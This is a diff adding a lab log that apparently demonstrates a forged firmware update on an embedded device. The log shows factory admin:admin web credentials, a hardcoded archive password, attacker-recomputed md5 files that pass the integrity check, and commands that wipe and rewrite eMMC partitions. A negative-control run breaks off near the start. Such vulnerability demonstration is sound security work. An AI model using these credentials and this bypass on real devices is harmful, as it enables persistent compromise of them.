@@ -1,0 +1,929 @@
+
+=== LAB B07-23 start ===
+Linux (none) 6.8.0-31-generic #31-Ubuntu SMP PREEMPT_DYNAMIC Sat Apr 20 02:32:42 UTC 2024 aarch64 GNU/Linux
+[lab] busybox: BusyBox v1.31.1 (2026-08-03 07:38:59 UTC) multi-call
+[lab] libc: libc-2.30.so
+[lab] shipped tools: /bin/simg2img(35496 bytes) /usr/bin/7za(1765784 bytes) /usr/bin/shred(17 bytes) 
+[lab] tty devices: console ptmx tty tty0 tty1 tty10 tty11 tty12 tty13 tty14 tty15 tty16 tty17 tty18 tty19 tty2 tty20 tty21 tty22 tty23 tty24 tty25 tty26 tty27 tty28 tty29 tty3 tty30 tty31 tty32 tty33 tty34 tty35 tty36 tty37 tty38 tty39 tty4 tty40 tty41 tty42 tty43 tty44 tty45 tty46 tty47 tty48 tty49 tty5 tty50 tty51 tty52 tty53 tty54 tty55 tty56 tty57 tty58 tty59 tty6 tty60 tty61 tty62 tty63 tty7 tty8 tty9 ttyAMA0 ttyAMA1 ttyS0 ttyS1 ttyS10 ttyS11 ttyS12 ttyS13 ttyS14 ttyS15 ttyS16 ttyS17 ttyS18 ttyS19 ttyS2 ttyS20 ttyS21 ttyS22 ttyS23 ttyS24 ttyS25 ttyS26 ttyS27 ttyS28 ttyS29 ttyS3 ttyS30 ttyS31 ttyS4 ttyS5 ttyS6 ttyS7 ttyS8 ttyS9 ttyprintk 
+[lab] /dev/ttyS1 -> /dev/ttyAMA1  /dev/ttyS3 -> /dev/tty1
+[lab] partition.cfg before update: aver-boot-part:1
+/lab/init: line 33: can't open /mnt/app/aver/go.sh: no such file
+/lab/init: line 33: can't open /mnt/app/aver/go.sh: no such file
+[lab] /mnt/app/aver/go.sh as shipped (vendor appfs):  lines, md5 
+
+=== LAB step 1: web-upload stand-in. After POST /system/ (lighttpd Basic auth, factory
+    admin:admin) the root FastCGI 'system' runs: tar -C /mnt/update -xvf /mnt/sky/isp.tar
+    The attacker-built package is unpacked the same way from /lab/isp_forged.tar
+[lab] tar rc=0
+[lab] package version.txt       : 0.0.0000.78
+[lab] package appfs.md5         : 81181f352619c5c03079e4ebbb58bf3f   <- recomputed by attacker
+[lab] package appfs.full.md5    : e27e37440d7e20c88f498943db7441f3   <- recomputed by attacker
+[lab] vendor appfs.full.md5     : 2334769bc1a9a8caa243cff78d4db164
+[lab] flasher to run            : /mnt/update/update/ISP/Bin/thanos
+[lab]   md5 27174603b54fd64969c2ed5f2a527aa7, 43480 bytes (vendor update/ISP/Bin/thanos, unmodified)
+[lab]   loader resolves: linux-vdso.so.1 libssl.so.1.1 libpthread.so.0 libcrypto.so.1.1 libc.so.6 libdl.so.2 libatomic.so.1 /lib/ld-linux-aarch64.so.1 
+
+=== LAB step 2: run the unmodified vendor flasher: /mnt/update/update/ISP/Bin/thanos go
+[Thanos]ISP Build at : Aug  4 2026 05:03:29 8.4.0
+
+tcflushed
+
+tcflushed
+[Thanos]start isp thread
+===>>>>POWER_CMP_SIZE=24
+readhand 538 timeout (4)!! readhand 538 timeout (3)!! readhand 538 timeout (2)!! [Thanos]clear_storage: remove files
+readhand 538 timeout (1)!! [Thanos]do_system: (rm -f /mnt/update/update/ISP/Kernel/nvt-evb.bin)
+cat: can't open '/mnt/var/MCU': No such file or directory
+[isp]ISP Power_compare:171 path=/mnt/update/update/ISP/Bin/NUC230/python_v8u0_programming.bin 
+===>>>>POWER_CMP_SIZE=24
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (rm -f /mnt/update/update/ISP/Kernel/atf.bin)
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (rm -f /mnt/update/update/ISP/Kernel/u-boot.bin)
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (rm -f /mnt/update/update/ISP/Kernel/Image.bin)
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (rm -f /mnt/update/update/ISP/Kernel/rootfs.ramdisk.bin.raw)
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (rm -f /mnt/sky/rootfs.rw.ext4.bin.raw)
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (rm -f /mnt/sky/appfs.ext4.emmc.bin.raw)
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (sync)
+
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (rm /mnt/sky/isp.tar)
+rm: can't remove '/mnt/sky/isp.tar': No such file or directory
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (sync)
+[Thanos]do_system: SUCCESS
+[Thanos]doisp: 584 remove /mnt/sky/isp.tar done
+[Thanos]do_system: (echo 3 > /proc/sys/vm/drop_caches)
+[Thanos]do_system: SUCCESS
+[Thanos]judge_rootfs_mount 376
+[Thanos]judge_rootfs_mount 390 file=aver-boot-part:1, part=1, iPart=1
+[Thanos]doisp: 591 boot_part_cur=1
+[Thanos]do_system: (echo 10 > /mnt/nfs/progress.txt)
+sh: can't create /mnt/nfs/progress.txt: nonexistent directory
+[Thanos]do_system: SUCCESS
+readhand 538 timeout (4)!! [Thanos]do_system_and_result: rt: /usr/bin/7za
+
+[Thanos]do_system_and_result: SUCCESS
+[Thanos][doisp] 7za enabled
+[Thanos]
+update_raw_partition: 504 updating /mnt/update/update/ISP/Kernel/nvt-evb.bin now...
+
+[Thanos]do_system: (7za x /mnt/update/update/ISP/Kernel/fdt.dat -pAVer3669 -o/mnt/update/update/ISP/Kernel)
+readhand 538 timeout (4)!! [Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: 7-Zip (a) [64] 16.02 : Copyright (c) 1999-2016 Igor Pavlov : 2016-05-21
+
+[Thanos]do_system: rt: p7zip Version 16.02 (locale=C,Utf16=off,HugeFiles=on,64 bits,2 CPUs LE)
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Scanning the drive for archives:
+
+[Thanos]do_system: rt: 1 file, 15848 bytes (16 KiB)
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Extracting archive: /mnt/update/update/ISP/Kernel/fdt.dat
+
+[Thanos]do_system: rt: --
+
+[Thanos]do_system: rt: Path = /mnt/update/update/ISP/Kernel/fdt.dat
+
+[Thanos]do_system: rt: Type = zip
+
+[Thanos]do_system: rt: Physical Size = 15848
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Everything is Ok
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Size:       138015
+
+[Thanos]do_system: rt: Compressed: 15848
+
+[Thanos]do_system: SUCCESS
+[Thanos]update_raw_partition: 512 untar /mnt/update/update/ISP/Kernel/fdt.dat done
+[Thanos]do_system: (rm /mnt/update/update/ISP/Kernel/fdt.dat)
+readhand 538 timeout (3)!! [Thanos]do_system: SUCCESS
+[Thanos]update_raw_partition: 518 remove /mnt/update/update/ISP/Kernel/fdt.dat done
+[Thanos]do_system: (cat /mnt/update/update/ISP/Kernel/nvt-evb.bin > /dev/mmcblk2p8)
+[Thanos]do_system: SUCCESS
+[Thanos]update_raw_partition: 537 update /mnt/update/update/ISP/Kernel/fdt.dat done
+[Thanos]compare_integrity 225, md5_build=cfd7a12948388ba4448cea365d750bad, result=cfd7a12948388ba4448cea365d750bad size=138015
+[Thanos]update_raw_partition: 543 md5 /dev/mmcblk2p8 ok
+[Thanos]do_system: (rm /mnt/update/update/ISP/Kernel/nvt-evb.bin)
+[Thanos]do_system: SUCCESS
+[Thanos]update_raw_partition: 556 remove /mnt/update/update/ISP/Kernel/nvt-evb.bin done
+[Thanos]do_system: (echo 3 > /proc/sys/vm/drop_caches)
+readhand 538 timeout (3)!! readhand 538 timeout (2)!! [Thanos]do_system: SUCCESS
+[Thanos]do_system: (sync)
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (echo 20 > /mnt/nfs/progress.txt)
+sh: can't create /mnt/nfs/progress.txt: nonexistent directory
+[Thanos]do_system: SUCCESS
+readhand 538 timeout (2)!! [Thanos]
+update_raw_partition: 504 updating /mnt/update/update/ISP/Kernel/Image.bin now...
+
+[Thanos]do_system: (7za x /mnt/update/update/ISP/Kernel/kernel.dat -pAVer3669 -o/mnt/update/update/ISP/Kernel)
+readhand 538 timeout (1)!! [Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: 7-Zip (a) [64] 16.02 : Copyright (c) 1999-2016 Igor Pavlov : 2016-05-21
+
+[Thanos]do_system: rt: p7zip Version 16.02 (locale=C,Utf16=off,HugeFiles=on,64 bits,2 CPUs LE)
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Scanning the drive for archives:
+
+[Thanos]do_system: rt: 1 file, 2873668 bytes (2807 KiB)
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Extracting archive: /mnt/update/update/ISP/Kernel/kernel.dat
+
+[Thanos]do_system: rt: --
+
+[Thanos]do_system: rt: Path = /mnt/update/update/ISP/Kernel/kernel.dat
+
+[Thanos]do_system: rt: Type = zip
+
+[Thanos]do_system: rt: Physical Size = 2873668
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Everything is Ok
+
+[Thanos]do_system: rt: 
+
+readhand 538 timeout (1)!! [Thanos]do_system: rt: Size:       2873466
+
+[Thanos]do_system: rt: Compressed: 2873668
+
+[Thanos]do_system: SUCCESS
+[Thanos]update_raw_partition: 512 untar /mnt/update/update/ISP/Kernel/kernel.dat done
+[Thanos]do_system: (rm /mnt/update/update/ISP/Kernel/kernel.dat)
+[Thanos]do_system: SUCCESS
+[Thanos]update_raw_partition: 518 remove /mnt/update/update/ISP/Kernel/kernel.dat done
+[Thanos]do_system: (cat /mnt/update/update/ISP/Kernel/Image.bin > /dev/mmcblk2p14)
+[Thanos]do_system: SUCCESS
+[Thanos]update_raw_partition: 537 update /mnt/update/update/ISP/Kernel/kernel.dat done
+
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[isp]ISP Power_compare:176 power51_checksum=0 
+[isp]ISP Power_compare:180 [0]  power51_checksum=0 retry !!!!
+===>>>>POWER_CMP_SIZE=24
+[Thanos]compare_integrity 225, md5_build=24aa0bf6f96c65f17a3e74bf7135323d, result=24aa0bf6f96c65f17a3e74bf7135323d size=2873466
+[Thanos]update_raw_partition: 543 md5 /dev/mmcblk2p14 ok
+[Thanos]do_system: (rm /mnt/update/update/ISP/Kernel/Image.bin)
+[Thanos]do_system: SUCCESS
+[Thanos]update_raw_partition: 556 remove /mnt/update/update/ISP/Kernel/Image.bin done
+[Thanos]do_system: (echo 3 > /proc/sys/vm/drop_caches)
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (sync)
+[Thanos]do_system: SUCCESS
+
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[Toshiba]toshiba_compare:551, toshiba 115fd36 0
+[Toshiba]prog flash, retry: 10
+[Thanos]do_system: (echo 50 > /mnt/nfs/progress.txt)
+sh: can't create /mnt/nfs/progress.txt: nonexistent directory
+[Thanos]do_system: (echo 10 > /mnt/nfs/progress.txt)
+[Thanos]do_system: SUCCESS
+sh: can't create /mnt/nfs/progress.txt: nonexistent directory
+[Thanos]do_system: SUCCESS
+[Thanos]
+update_raw_partition: 504 updating /mnt/update/update/ISP/Kernel/rootfs.ramdisk.bin.raw now...
+
+[Thanos]do_system: (7za x /mnt/update/update/ISP/Kernel/ramdisk.dat -pAVer3669 -o/mnt/update/update/ISP/Kernel)
+[Toshiba]switsh to isp mod
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: 7-Zip (a) [64] 16.02 : Copyright (c) 1999-2016 Igor Pavlov : 2016-05-21
+
+[Thanos]do_system: rt: p7zip Version 16.02 (locale=C,Utf16=off,HugeFiles=on,64 bits,2 CPUs LE)
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Scanning the drive for archives:
+
+[Thanos]do_system: rt: 1 file, 15949028 bytes (16 MiB)
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Extracting archive: /mnt/update/update/ISP/Kernel/ramdisk.dat
+
+readhand 538 timeout (4)!! readhand 538 timeout (4)!! readhand 538 timeout (3)!! readhand 538 timeout (3)!! readhand 538 timeout (2)!! readhand 538 timeout (2)!! readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 No such file or directory ===== 
+[isp]cmd: f4, fail (rt : -1)
+readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[isp]ISP Power_compare:176 power51_checksum=0 
+[isp]ISP Power_compare:180 [1]  power51_checksum=0 retry !!!!
+===>>>>POWER_CMP_SIZE=24
+[Thanos]do_system: rt: --
+
+[Thanos]do_system: rt: Path = /mnt/update/update/ISP/Kernel/ramdisk.dat
+
+[Thanos]do_system: rt: Type = zip
+
+[Thanos]do_system: rt: Physical Size = 15949028
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Everything is Ok
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Size:       19531543
+
+[Thanos]do_system: rt: Compressed: 15949028
+
+[Thanos]do_system: SUCCESS
+[Thanos]update_raw_partition: 512 untar /mnt/update/update/ISP/Kernel/ramdisk.dat done
+[Thanos]do_system: (rm /mnt/update/update/ISP/Kernel/ramdisk.dat)
+readhand 538 timeout (4)!! [Thanos]do_system: SUCCESS
+[Thanos]update_raw_partition: 518 remove /mnt/update/update/ISP/Kernel/ramdisk.dat done
+[Thanos]do_system: (cat /mnt/update/update/ISP/Kernel/rootfs.ramdisk.bin.raw > /dev/mmcblk2p4)
+[Thanos]do_system: SUCCESS
+[Thanos]update_raw_partition: 537 update /mnt/update/update/ISP/Kernel/ramdisk.dat done
+[Thanos]compare_integrity 225, md5_build=66c5b68a028c9359b7e429f3f83c2def, result=66c5b68a028c9359b7e429f3f83c2def size=19531543
+[Thanos]update_raw_partition: 543 md5 /dev/mmcblk2p4 ok
+[Thanos]do_system: (rm /mnt/update/update/ISP/Kernel/rootfs.ramdisk.bin.raw)
+[Thanos]do_system: SUCCESS
+[Thanos]update_raw_partition: 556 remove /mnt/update/update/ISP/Kernel/rootfs.ramdisk.bin.raw done
+[Thanos]do_system: (echo 3 > /proc/sys/vm/drop_caches)
+readhand 538 timeout (3)!! [Thanos]do_system: SUCCESS
+[Thanos]do_system: (sync)
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (echo 60 > /mnt/nfs/progress.txt)
+sh: can't create /mnt/nfs/progress.txt: nonexistent directory
+[Thanos]do_system: SUCCESS
+[Thanos]
+update_ext4_partition: 406 updating /mnt/sky/rootfs.rw.ext4.bin.raw now...
+
+readhand 538 timeout (2)!! [Thanos]do_system: (7za x /mnt/update/update/ISP/Kernel/rootfs.dat -pAVer3669 -o/mnt/sky)
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: 7-Zip (a) [64] 16.02 : Copyright (c) 1999-2016 Igor Pavlov : 2016-05-21
+
+[Thanos]do_system: rt: p7zip Version 16.02 (locale=C,Utf16=off,HugeFiles=on,64 bits,2 CPUs LE)
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Scanning the drive for archives:
+
+[Thanos]do_system: rt: 1 file, 52670053 bytes (51 MiB)
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Extracting archive: /mnt/update/update/ISP/Kernel/rootfs.dat
+
+readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[isp]ISP Power_compare:176 power51_checksum=0 
+[isp]ISP Power_compare:180 [2]  power51_checksum=0 retry !!!!
+===>>>>POWER_CMP_SIZE=24
+readhand 538 timeout (4)!! [Thanos]do_system: (echo 20 > /mnt/nfs/progress.txt)
+sh: can't create /mnt/nfs/progress.txt: nonexistent directory
+[Thanos]do_system: SUCCESS
+readhand 538 timeout (3)!! [Toshiba]toshiba_342_isp:668 write boot
+[Thanos]do_system: (echo 30 > /mnt/nfs/progress.txt)
+sh: can't create /mnt/nfs/progress.txt: nonexistent directory
+[Thanos]do_system: SUCCESS
+readhand 538 timeout (2)!! readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[isp]ISP Power_compare:176 power51_checksum=0 
+[isp]ISP Power_compare:180 [3]  power51_checksum=0 retry !!!!
+===>>>>POWER_CMP_SIZE=24
+readn 455 read timeout!! exit!!
+readhand 538 timeout (4)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (3)!! readhand 538 timeout (2)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[isp]ISP Power_compare:176 power51_checksum=0 
+[isp]ISP Power_compare:180 [4]  power51_checksum=0 retry !!!!
+===>>>>POWER_CMP_SIZE=24
+readn 455 read timeout!! exit!!
+readhand 538 timeout (4)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (3)!! readhand 538 timeout (2)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[isp]ISP Power_compare:176 power51_checksum=0 
+[isp]ISP Power_compare:180 [5]  power51_checksum=0 retry !!!!
+===>>>>POWER_CMP_SIZE=24
+readn 455 read timeout!! exit!!
+readhand 538 timeout (4)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (3)!! readhand 538 timeout (2)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[isp]ISP Power_compare:176 power51_checksum=0 
+[isp]ISP Power_compare:180 [6]  power51_checksum=0 retry !!!!
+===>>>>POWER_CMP_SIZE=24
+readn 455 read timeout!! exit!!
+readhand 538 timeout (4)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (3)!! readhand 538 timeout (2)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (1)!! [Thanos]do_system: rt: --
+
+[Thanos]do_system: rt: Path = /mnt/update/update/ISP/Kernel/rootfs.dat
+
+[Thanos]do_system: rt: Type = zip
+
+[Thanos]do_system: rt: Physical Size = 52670053
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Everything is Ok
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Size:       145550924
+
+[Thanos]do_system: rt: Compressed: 52670053
+
+[Thanos]do_system: SUCCESS
+[Thanos]update_ext4_partition: 414 untar /mnt/update/update/ISP/Kernel/rootfs.dat done
+[Thanos]do_system: (rm /mnt/update/update/ISP/Kernel/rootfs.dat)
+
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[isp]ISP Power_compare:176 power51_checksum=0 
+[isp]ISP Power_compare:180 [7]  power51_checksum=0 retry !!!!
+===>>>>POWER_CMP_SIZE=24
+[Thanos]do_system: SUCCESS
+[Thanos]update_ext4_partition: 420 remove /mnt/update/update/ISP/Kernel/rootfs.dat done
+[Thanos]update_ext4_partition: 435 clean /dev/mmcblk2p5 ...
+[Thanos]do_system: (dd if=/dev/zero of=/dev/mmcblk2p5 bs=1048576 count=160)
+readn 455 read timeout!! exit!!
+readhand 538 timeout (4)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (3)!! readhand 538 timeout (2)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[isp]ISP Power_compare:176 power51_checksum=0 
+[isp]ISP Power_compare:180 [8]  power51_checksum=0 retry !!!!
+===>>>>POWER_CMP_SIZE=24
+readn 455 read timeout!! exit!!
+readhand 538 timeout (4)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (3)!! readhand 538 timeout (2)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[isp]ISP Power_compare:176 power51_checksum=0 
+[isp]ISP Power_compare:180 [9]  power51_checksum=0 retry !!!!
+[isp]Power_compare:193, POWER 2b0391 0
+[isp][power] power_isp:235
+[isp]DeviceSync:839, 
+160+0 records in
+160+0 records out
+167772160 bytes (160.0MB) copied, 6.247318 seconds, 25.6MB/s
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (simg2img /mnt/sky/rootfs.rw.ext4.bin.raw /dev/mmcblk2p5)
+readn 455 read timeout!! exit!!
+readhand 538 timeout (4)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (3)!! readhand 538 timeout (2)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 02, fail (rt : -1)
+[isp][power] Isp Start fail!! exit!!
+[Thanos][power] isp fail!!
+[Thanos]do_system: (echo -128 > /mnt/nfs/progress.txt)
+sh: can't create /mnt/nfs/progress.txt: nonexistent directory
+[Thanos]do_system: SUCCESS
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+[Thanos]do_system: SUCCESS
+[Thanos]update_ext4_partition: 448 update /mnt/update/update/ISP/Kernel/rootfs.dat done
+readn 455 read timeout!! exit!!
+[Thanos]compare_integrity 225, md5_build=784c9832d3682de47c6d0ee86ee3570a, result=784c9832d3682de47c6d0ee86ee3570a size=167772160
+[Thanos]update_ext4_partition: 476 md5 /dev/mmcblk2p5 ok
+readn 455 read timeout!! exit!!
+[Thanos]do_system: (rm /mnt/sky/rootfs.rw.ext4.bin.raw)
+[Thanos]do_system: SUCCESS
+[Thanos]update_ext4_partition: 489 remove /mnt/sky/rootfs.rw.ext4.bin.raw done
+[Thanos]do_system: (echo 3 > /proc/sys/vm/drop_caches)
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (sync)
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (echo 70 > /mnt/nfs/progress.txt)
+sh: can't create /mnt/nfs/progress.txt: nonexistent directory
+[Thanos]do_system: SUCCESS
+[Thanos]
+update_ext4_partition: 406 updating /mnt/sky/appfs.ext4.emmc.bin.raw now...
+
+[Thanos]do_system: (7za x /mnt/update/update/ISP/Kernel/appfs.dat -pAVer3669 -o/mnt/sky)
+readn 455 read timeout!! exit!!
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: 7-Zip (a) [64] 16.02 : Copyright (c) 1999-2016 Igor Pavlov : 2016-05-21
+
+[Thanos]do_system: rt: p7zip Version 16.02 (locale=C,Utf16=off,HugeFiles=on,64 bits,2 CPUs LE)
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Scanning the drive for archives:
+
+[Thanos]do_system: rt: 1 file, 89247802 bytes (86 MiB)
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Extracting archive: /mnt/update/update/ISP/Kernel/appfs.dat
+
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+[Thanos]do_system: rt: --
+
+[Thanos]do_system: rt: Path = /mnt/update/update/ISP/Kernel/appfs.dat
+
+[Thanos]do_system: rt: Type = 7z
+
+[Thanos]do_system: rt: Physical Size = 89247802
+
+[Thanos]do_system: rt: Headers Size = 170
+
+[Thanos]do_system: rt: Method = Deflate 7zAES
+
+[Thanos]do_system: rt: Solid = -
+
+[Thanos]do_system: rt: Blocks = 1
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Everything is Ok
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Size:       157557316
+
+[Thanos]do_system: rt: Compressed: 89247802
+
+[Thanos]do_system: SUCCESS
+[Thanos]update_ext4_partition: 414 untar /mnt/update/update/ISP/Kernel/appfs.dat done
+[Thanos]do_system: (rm /mnt/update/update/ISP/Kernel/appfs.dat)
+[Thanos]do_system: SUCCESS
+[Thanos]update_ext4_partition: 420 remove /mnt/update/update/ISP/Kernel/appfs.dat done
+[Thanos]update_ext4_partition: 435 clean /dev/mmcblk2p6 ...
+[Thanos]do_system: (dd if=/dev/zero of=/dev/mmcblk2p6 bs=1048576 count=192)
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+192+0 records in
+192+0 records out
+201326592 bytes (192.0MB) copied, 6.989219 seconds, 27.5MB/s
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (simg2img /mnt/sky/appfs.ext4.emmc.bin.raw /dev/mmcblk2p6)
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+[Thanos]do_system: SUCCESS
+[Thanos]update_ext4_partition: 448 update /mnt/update/update/ISP/Kernel/appfs.dat done
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+[Thanos]compare_integrity 225, md5_build=e27e37440d7e20c88f498943db7441f3
+, result=e27e37440d7e20c88f498943db7441f3 size=201326592
+[Thanos]update_ext4_partition: 480 md5 /dev/mmcblk2p6 fail
+[Thanos][nvt] isp error
+[Thanos]do_system: (echo -512 > /mnt/nfs/progress.txt)
+sh: can't create /mnt/nfs/progress.txt: nonexistent directory
+[Thanos]do_system: SUCCESS
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+[Toshiba]toshiba_342_isp:681 write boot fail, retry:9
+[Toshiba]prog flash, retry: 9
+[Thanos]do_system: (echo 10 > /mnt/nfs/progress.txt)
+sh: can't create /mnt/nfs/progress.txt: nonexistent directory
+[Thanos]do_system: SUCCESS
+[Toshiba]switsh to isp mod
+readhand 538 timeout (4)!! readhand 538 timeout (3)!! readhand 538 timeout (2)!! readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 No such file or directory ===== 
+[isp]cmd: f4, fail (rt : -1)
+[Thanos]do_system: (echo 20 > /mnt/nfs/progress.txt)
+sh: can't create /mnt/nfs/progress.txt: nonexistent directory
+[Thanos]do_system: SUCCESS
+[Toshiba]toshiba_342_isp:668 write boot
+[Thanos]do_system: (echo 30 > /mnt/nfs/progress.txt)
+sh: can't create /mnt/nfs/progress.txt: nonexistent directory
+[Thanos]do_system: SUCCESS
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+[lab] forged package: flasher still running 60 s after its final line -> killed (the device reboots here)
+readn 455 read timeout!! exit!!
+
+=== LAB step 3: negative control. Same package, but fdt.md5 replaced by a wrong digest
+    (no recomputation possible) -> the flasher must abort at the first partition
+[lab] partition.cfg before control: aver-boot-part:1
+[Thanos]ISP Build at : Aug  4 2026 05:03:29 8.4.0
+
+tcflushed
+
+tcflushed
+[Thanos]start isp thread
+===>>>>POWER_CMP_SIZE=24
+readhand 538 timeout (4)!! readhand 538 timeout (3)!! readhand 538 timeout (2)!! [Thanos]clear_storage: remove files
+readhand 538 timeout (1)!! [Thanos]do_system: (rm -f /mnt/update/update/ISP/Kernel/nvt-evb.bin)
+[Thanos]do_system: SUCCESS
